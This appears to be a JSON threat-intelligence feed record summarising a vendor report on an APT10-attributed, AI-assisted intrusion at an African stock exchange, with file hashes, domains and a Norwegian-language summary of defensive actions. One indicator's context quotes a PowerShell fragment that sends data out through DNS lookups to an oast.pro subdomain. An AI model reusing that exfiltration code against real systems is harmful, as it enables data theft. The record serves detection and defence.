@@ -1,0 +1,309 @@
+{
+ "id": "b0150ee01dbc",
+ "url": "https://www.security.com/threat-intelligence/african-stock-exchange-ai-assisted-attack",
+ "title": "Major African Stock Exchange Targeted in AI-Assisted Attack 19 Nov 2026 12 Min Read",
+ "source_id": "symantec",
+ "source_name": "Symantec / Carbon Black Threat Hunter Team",
+ "source_kind": "vendor",
+ "source_tier": 2,
+ "published": null,
+ "first_seen": "2026-12-11T14:05:03Z",
+ "feed_excerpt": "",
+ "attribution": {
+  "state_score": 9.5,
+  "countries": [
+   "china"
+  ],
+  "primary_actors": [
+   {
+    "name": "APT10",
+    "country": "china",
+    "sponsor": "MSS Tianjin",
+    "telecom_focus": false,
+    "mentions": 2,
+    "in_title": false,
+    "source": "katalog",
+    "matched": [
+     "APT10",
+     "Cicada"
+    ]
+   }
+  ],
+  "actors": [
+   {
+    "name": "APT10",
+    "country": "china",
+    "sponsor": "MSS Tianjin",
+    "telecom_focus": false,
+    "mentions": 2,
+    "matched": [
+     "APT10",
+     "Cicada"
+    ],
+    "in_title": false,
+    "weak_only": false
+   }
+  ],
+  "other_actor_names": [],
+  "attribution_phrases": [
+   "China-linked",
+   "Chinese espionage"
+  ]
+ },
+ "relevance": {
+  "score": 24,
+  "categories": {
+   "cloud_identity": {
+    "label": "Sky og identitet",
+    "score": 14.4,
+    "keywords": [
+     "AWS",
+     "Kubernetes",
+     "SharePoint"
+    ]
+   },
+   "supply_chain": {
+    "label": "Leverandørkjede og IT-tjenester",
+    "score": 3.6,
+    "keywords": [
+     "source code"
+    ]
+   }
+  },
+  "telecom_actor": false
+ },
+ "iocs": [
+  {
+   "type": "domain",
+   "value": "danoam334iqjo0ap2scg6ofosjxfgqhsa.oast.pro",
+   "confidence": "high",
+   "origin": "article",
+   "defanged": true,
+   "context": "457189de37d8adaadc9c084b78eb7be9a9820c81 – vsperfcmd.exe Network IOCs danoam334iqjo0ap2scg6ofosjxfgqhsa.oast.pro"
+  },
+  {
+   "type": "domain",
+   "value": "oast.pro",
+   "confidence": "high",
+   "origin": "article",
+   "defanged": true,
+   "context": "each chunk. The names were unique subdomains of a single token under oast.pro, a public out-of-band testing service. The output would have left the"
+  },
+  {
+   "type": "domain",
+   "value": "v.wmi1.danoam334iqjo0ap2scg6ofosjxfgqhsa.oast.pro",
+   "confidence": "medium",
+   "origin": "article",
+   "context": "$i) $v = $b.Substring($i, $n) try { [Net.Dns]::GetHostAddresses(\"$i.$v.wmi1.danoam334iqjo0ap2scg6ofosjxfgqhsa.oast.pro\") | Out-Null } catch {} } None of these signals is conclusive on its"
+  },
+  {
+   "type": "sha256",
+   "value": "002ce0d28ec990aadbbc89df457189de37d8adaadc9c084b78eb7be9a9820c81",
+   "confidence": "high",
+   "origin": "article",
+   "context": "1887418de304ca182afb4f4fecfe95937068f11fc798778c2ca95e3f – mfeann.exe 002ce0d28ec990aadbbc89df457189de37d8adaadc9c084b78eb7be9a9820c81 – vsperfcmd.exe Network IOCs danoam334iqjo0ap2scg6ofosjxfgqhsa.oast.p"
+  },
+  {
+   "type": "sha256",
+   "value": "0ad7e39ce6b9b7637a002c352637089f6ccf8ae39206a7d895266b21ca26ff0f",
+   "confidence": "high",
+   "origin": "article",
+   "context": "59b73fd405adbb598072395bd26e5 – Persistence implant (ShellcodeLoader) 0ad7e39ce6b9b7637a002c352637089f6ccf8ae39206a7d895266b21ca26ff0f – RC4-encrypted loader 2e223e3c6dc7a130f0281a6c608cd58c153ec026c020c8"
+  },
+  {
+   "type": "sha256",
+   "value": "0f2c40d31887418de304ca182afb4f4fecfe95937068f11fc798778c2ca95e3f",
+   "confidence": "high",
+   "origin": "article",
+   "context": "aa81fe1aa92125b548063863dbca2011cef658ce – Not available for analysis 0f2c40d31887418de304ca182afb4f4fecfe95937068f11fc798778c2ca95e3f – mfeann.exe 002ce0d28ec990aadbbc89df457189de37d8adaadc9c084b78eb7be9"
+  },
+  {
+   "type": "sha256",
+   "value": "1363534d205ad60f6700d81f2af2c0ce6d959b73fd405adbb598072395bd26e5",
+   "confidence": "high",
+   "origin": "article",
+   "context": "ef5f – Persistence implant that hijacks the Avast wsc_proxy component 1363534d205ad60f6700d81f2af2c0ce6d959b73fd405adbb598072395bd26e5 – Persistence implant (ShellcodeLoader) 0ad7e39ce6b9b7637a002c3526370"
+  },
+  {
+   "type": "sha256",
+   "value": "152c125eacdacc69406b120afd95994eef0f7a0cd638c2d8723e64f79344a336",
+   "confidence": "high",
+   "origin": "article",
+   "context": "21597232fb2f5a4111bf3dfad32c736b789d77127310ef – Cobalt Strike beacon 152c125eacdacc69406b120afd95994eef0f7a0cd638c2d8723e64f79344a336 – Cobalt Strike beacon 8129e103509f00f40a6a2740b76bc3f9449ac09cd9222b"
+  },
+  {
+   "type": "sha256",
+   "value": "1c1704d789332c4d6ce57139d27194ac64c27bfbb1368f1006ffc3c96f3bcb80",
+   "confidence": "high",
+   "origin": "article",
+   "context": "1e5a – Loader that decodes mfeann.log and injects it as x64 shellcode 1c1704d789332c4d6ce57139d27194ac64c27bfbb1368f1006ffc3c96f3bcb80 – Nim-compiled DLL impersonating VSPMsg.dll, loader for Msg.log 3ca9d"
+  },
+  {
+   "type": "sha256",
+   "value": "242c411cd415d55e67aae75759e5c07720fcdddc0378b5e35d4c1e4ab2b01eb8",
+   "confidence": "high",
+   "origin": "article",
+   "context": "45493a7f01a548293f412972ce – Similar loader, host process svchost.exe 242c411cd415d55e67aae75759e5c07720fcdddc0378b5e35d4c1e4ab2b01eb8 – Similar loader, host process svchost.exe af3737ba032b8c5d3403064899"
+  },
+  {
+   "type": "sha256",
+   "value": "26dc22c99e5e88363818e56dc5883258f048e426c9aa515887bf5d06872782f9",
+   "confidence": "high",
+   "origin": "article",
+   "context": "6a2740b76bc3f9449ac09cd9222ba289e52e86f31f616e – Cobalt Strike beacon 26dc22c99e5e88363818e56dc5883258f048e426c9aa515887bf5d06872782f9 – Not available for analysis 53ddb6c51aca4bd6b00ed83a8019ee1440351f8e"
+  },
+  {
+   "type": "sha256",
+   "value": "2e223e3c6dc7a130f0281a6c608cd58c153ec026c020c8a661b60a1e285140bf",
+   "confidence": "high",
+   "origin": "article",
+   "context": "002c352637089f6ccf8ae39206a7d895266b21ca26ff0f – RC4-encrypted loader 2e223e3c6dc7a130f0281a6c608cd58c153ec026c020c8a661b60a1e285140bf – Utility that base64-encodes beacon.bin, XORs it with 0x53 and write"
+  },
+  {
+   "type": "sha256",
+   "value": "30dc80cb4c791d80eb21597232fb2f5a4111bf3dfad32c736b789d77127310ef",
+   "confidence": "high",
+   "origin": "article",
+   "context": "26776bb26b08719721d108f6947fd22af1d5e7cac33edc – Cobalt Strike beacon 30dc80cb4c791d80eb21597232fb2f5a4111bf3dfad32c736b789d77127310ef – Cobalt Strike beacon 152c125eacdacc69406b120afd95994eef0f7a0cd638c2"
+  },
+  {
+   "type": "sha256",
+   "value": "3ca9d65046420592e726776bb26b08719721d108f6947fd22af1d5e7cac33edc",
+   "confidence": "high",
+   "origin": "article",
+   "context": "bcb80 – Nim-compiled DLL impersonating VSPMsg.dll, loader for Msg.log 3ca9d65046420592e726776bb26b08719721d108f6947fd22af1d5e7cac33edc – Cobalt Strike beacon 30dc80cb4c791d80eb21597232fb2f5a4111bf3dfad32c"
+  },
+  {
+   "type": "sha256",
+   "value": "53ddb6c51aca4bd6b00ed83a8019ee1440351f8eeb95a7b6c74a2b75210d85b2",
+   "confidence": "high",
+   "origin": "article",
+   "context": "c5883258f048e426c9aa515887bf5d06872782f9 – Not available for analysis 53ddb6c51aca4bd6b00ed83a8019ee1440351f8eeb95a7b6c74a2b75210d85b2 – Not available for analysis af295b5081ccdfd601a0aaecaa81fe1aa92125b5"
+  },
+  {
+   "type": "sha256",
+   "value": "5a2f093f7ae25c5e381647549496acf375e18dd95263b921518e340ee78e5377",
+   "confidence": "high",
+   "origin": "article",
+   "context": "t base64-encodes beacon.bin, XORs it with 0x53 and writes Default.xml 5a2f093f7ae25c5e381647549496acf375e18dd95263b921518e340ee78e5377 – DLL loader that runs only inside svchost, decrypts WindowsUpdate.xm"
+  },
+  {
+   "type": "sha256",
+   "value": "5c4f6e21877dfd71e3e95254c6193457e9aab10aca7459ddaeb6d711997190de",
+   "confidence": "high",
+   "origin": "article",
+   "context": "2ada979ad2c53ece0b5cb84100c4df0a024b4b363e96cb6a67469e30d5 - Mimikatz 5c4f6e21877dfd71e3e95254c6193457e9aab10aca7459ddaeb6d711997190de - Loader 982750f4f9edd2ef51b9972a1018a8777bd9d65e0d2e43977a522bdc73dd"
+  },
+  {
+   "type": "sha256",
+   "value": "5fd9a352d1bec4a11134ee140aa278d07d720b45493a7f01a548293f412972ce",
+   "confidence": "high",
+   "origin": "article",
+   "context": "f3bccc9355a0afc0171e413230 – Similar loader, host process svchost.exe 5fd9a352d1bec4a11134ee140aa278d07d720b45493a7f01a548293f412972ce – Similar loader, host process svchost.exe 242c411cd415d55e67aae75759"
+  },
+  {
+   "type": "sha256",
+   "value": "6b3061d6e042744bb484b725031e7916b31ad224318a8c0441b9ead14ab853d5",
+   "confidence": "high",
+   "origin": "article",
+   "context": "d9f67b626f99b2f0f5082202 – Similar loader, host process VSPerfCmd.exe 6b3061d6e042744bb484b725031e7916b31ad224318a8c0441b9ead14ab853d5 – DLL loader that decrypts setting.dat with a repeating 16-byte XOR k"
+  },
+  {
+   "type": "sha256",
+   "value": "8129e103509f00f40a6a2740b76bc3f9449ac09cd9222ba289e52e86f31f616e",
+   "confidence": "high",
+   "origin": "article",
+   "context": "6b120afd95994eef0f7a0cd638c2d8723e64f79344a336 – Cobalt Strike beacon 8129e103509f00f40a6a2740b76bc3f9449ac09cd9222ba289e52e86f31f616e – Cobalt Strike beacon 26dc22c99e5e88363818e56dc5883258f048e426c9aa51"
+  },
+  {
+   "type": "sha256",
+   "value": "85e75e78a545d2fe11ac19385cc8c0789e1056a2cd4edfec32a6a6b113001e5a",
+   "confidence": "high",
+   "origin": "article",
+   "context": "ts setting.dat with a repeating 16-byte XOR key and maps it in memory 85e75e78a545d2fe11ac19385cc8c0789e1056a2cd4edfec32a6a6b113001e5a – Loader that decodes mfeann.log and injects it as x64 shellcode 1c17"
+  },
+  {
+   "type": "sha256",
+   "value": "8940de2ada979ad2c53ece0b5cb84100c4df0a024b4b363e96cb6a67469e30d5",
+   "confidence": "high",
+   "origin": "article",
+   "context": "detect and block that file. Indicators of Compromise File indicators 8940de2ada979ad2c53ece0b5cb84100c4df0a024b4b363e96cb6a67469e30d5 - Mimikatz 5c4f6e21877dfd71e3e95254c6193457e9aab10aca7459ddaeb6d71199"
+  },
+  {
+   "type": "sha256",
+   "value": "982750f4f9edd2ef51b9972a1018a8777bd9d65e0d2e43977a522bdc73ddef5f",
+   "confidence": "high",
+   "origin": "article",
+   "context": "6e21877dfd71e3e95254c6193457e9aab10aca7459ddaeb6d711997190de - Loader 982750f4f9edd2ef51b9972a1018a8777bd9d65e0d2e43977a522bdc73ddef5f – Persistence implant that hijacks the Avast wsc_proxy component 1363"
+  },
+  {
+   "type": "sha256",
+   "value": "9b4dadaa55479727f7c0034ff9c07165597b9a9a9376b6e564634eeaf1c6b876",
+   "confidence": "high",
+   "origin": "article",
+   "context": "ts setting.dat with a repeating 16-byte XOR key and maps it in memory 9b4dadaa55479727f7c0034ff9c07165597b9a9a9376b6e564634eeaf1c6b876 – DLL loader that decrypts setting.dat with a repeating 16-byte XOR k"
+  },
+  {
+   "type": "sha256",
+   "value": "af295b5081ccdfd601a0aaecaa81fe1aa92125b548063863dbca2011cef658ce",
+   "confidence": "high",
+   "origin": "article",
+   "context": "8019ee1440351f8eeb95a7b6c74a2b75210d85b2 – Not available for analysis af295b5081ccdfd601a0aaecaa81fe1aa92125b548063863dbca2011cef658ce – Not available for analysis 0f2c40d31887418de304ca182afb4f4fecfe9593"
+  },
+  {
+   "type": "sha256",
+   "value": "af3737ba032b8c5d3403064899ab6cc48610a397d9f67b626f99b2f0f5082202",
+   "confidence": "high",
+   "origin": "article",
+   "context": "dc0378b5e35d4c1e4ab2b01eb8 – Similar loader, host process svchost.exe af3737ba032b8c5d3403064899ab6cc48610a397d9f67b626f99b2f0f5082202 – Similar loader, host process VSPerfCmd.exe 6b3061d6e042744bb484b725"
+  },
+  {
+   "type": "sha256",
+   "value": "b1155f47910f032217352c3a302c01de4d15cabda34331d2866f5d7a52b3ecde",
+   "confidence": "high",
+   "origin": "article",
+   "context": "crypts WindowsUpdate.xml with XOR 0x53 and maps the payload in memory b1155f47910f032217352c3a302c01de4d15cabda34331d2866f5d7a52b3ecde – Similar loader, host process svchost.exe b737eae170534f5965b90f4af8"
+  },
+  {
+   "type": "sha256",
+   "value": "b737eae170534f5965b90f4af807cb3f728498f3bccc9355a0afc0171e413230",
+   "confidence": "high",
+   "origin": "article",
+   "context": "bda34331d2866f5d7a52b3ecde – Similar loader, host process svchost.exe b737eae170534f5965b90f4af807cb3f728498f3bccc9355a0afc0171e413230 – Similar loader, host process svchost.exe 5fd9a352d1bec4a11134ee140a"
+  },
+  {
+   "type": "sha256",
+   "value": "d732660db5af253aacbc580d6114d59d233c48b3a5ead6dcfcb55246252abed2",
+   "confidence": "high",
+   "origin": "article",
+   "context": "ts setting.dat with a repeating 16-byte XOR key and maps it in memory d732660db5af253aacbc580d6114d59d233c48b3a5ead6dcfcb55246252abed2 – DLL loader that decrypts setting.dat with a repeating 16-byte XOR k"
+  }
+ ],
+ "attachments": [],
+ "ioc_counts": {
+  "domain": 3,
+  "sha256": 26
+ },
+ "summary": {
+  "state_nexus": "china",
+  "state_nexus_rationale": "Regelbasert: basert på aktørnavn og attribusjonsfraser i teksten.",
+  "actors": [
+   "APT10"
+  ],
+  "executive_summary": "Symantec / Carbon Black Threat Hunter Team rapporterer aktivitet knyttet til Kina: APT10 (Kina, MSS Tianjin). Relevansområder for oss: sky og identitet, leverandørkjede og it-tjenester. Det er trukket ut 3 nettverksindikatorer og 26 filhasher.",
+  "key_points": [],
+  "targeted_sectors": [],
+  "telecom_tech_relevance": null,
+  "relevance_rationale": "",
+  "recommended_actions": [
+   "Søk etter nettverksindikatorene i DNS-, proxy-, NetFlow- og brannmurlogger (minst 90 dager tilbake).",
+   "Søk etter filhashene i EDR og legg dem inn i blokkeringslister.",
+   "Les primærkilden for TTP-er og deteksjonslogikk."
+  ],
+  "confidence": "lav",
+  "benign_iocs": [],
+  "generated_by": "regelbasert"
+ },
+ "priority": "middels",
+ "priority_score": 38
+}
